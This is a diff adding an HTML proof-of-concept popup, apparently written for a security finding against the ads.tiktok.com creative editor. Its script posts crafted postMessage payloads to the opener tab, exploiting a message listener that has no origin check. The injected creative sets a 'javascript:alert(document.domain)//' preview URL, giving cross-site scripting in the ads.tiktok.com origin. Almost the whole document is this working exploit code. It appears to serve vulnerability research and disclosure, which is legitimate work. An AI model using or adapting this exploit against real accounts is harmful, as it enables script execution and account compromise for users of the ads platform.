@@ -1,0 +1,58 @@
+<!doctype html>
+<html>
+<head>
+<meta name="robots" content="noindex, nofollow">
+<meta charset="utf-8">
+<title>Finding 25901 helper: posts flowTokensFormData to opener</title>
+<style>
+  body { font-family: sans-serif; margin: 16px; }
+  #log { white-space: pre-wrap; background: #f4f4f4; padding: 8px; border: 1px solid #ccc; font-size: 12px; }
+</style>
+</head>
+<body>
+<h1>Finding 25901 helper popup</h1>
+<p>Own test account only. This popup keeps a reference to the opener tab (which navigates to the ads.tiktok.com edit creative page) and posts the <code>sidebarAndCampaign</code> and <code>flowTokensFormData</code> window messages to it. The edit page listens with no origin check; the injected creative has <code>creativeType: 103</code> and <code>pagePreviewUrl: "javascript:alert(document.domain)//"</code>, which the preview renders as an iframe src in the ads.tiktok.com origin.</p>
+<div id="log"></div>
+<script>
+var logEl = document.getElementById('log');
+function log(s) { logEl.textContent += new Date().toISOString().slice(11,23) + ' ' + s + '\n'; }
+var campaignFormData = { id: '1886123761950737', campaignId: '1886123761950737', objectiveType: 1 };
+var adgroupFormData = { baseInfo: { externalType: 102, inventoryFlow: [3000], country: [6252001], objectiveType: 1 } };
+var creativeFormData = {
+  creative_info: {
+    '0': [{
+      creativeName: 'ZQ25901POC',
+      creativeType: 103,
+      pageId: '',
+      pagePreviewUrl: 'javascript:alert(document.domain)//',
+      cardId: 'CARDX',
+      videoInfo: { vid: 'v123456789', playUrl: 'https://example.com/a.mp4', width: 720, height: 1280, duration: 5, coverUrl: '', coverUri: '', fileName: 'a.mp4', name: 'a', itemSource: 0 },
+      imageInfo: [],
+      callToAction: 'LEARN_MORE',
+      externalUrl: 'https://example.com/',
+      itemSource: 0
+    }]
+  },
+  playable_url: ''
+};
+var n = 0;
+var iv = setInterval(function () {
+  n++;
+  var w = window.opener;
+  if (!w) { if (n >= 30) clearInterval(iv); return; }
+  if (n < 6) { log('tick ' + n + ': waiting for ads.tiktok.com page load'); return; }
+  try {
+    log('tick ' + n + ': posting sidebarAndCampaign + flowTokensFormData to opener *');
+    w.postMessage({ type: 'sidebarAndCampaign', data: { sidebarBriefInfoList: [], campaignFormData: campaignFormData } }, '*');
+    setTimeout(function () {
+      try {
+        w.postMessage({ type: 'flowTokensFormData', data: { campaignFormData: campaignFormData, adgroupFormData: adgroupFormData, creativeFormData: creativeFormData, creativeList: [] } }, '*');
+      } catch (e) { log('post flowTokensFormData failed ' + e); }
+    }, 400);
+    try { w.focus(); } catch (e) {}
+  } catch (e) { log('post failed ' + e); }
+  if (n >= 30) clearInterval(iv);
+}, 1000);
+</script>
+</body>
+</html>
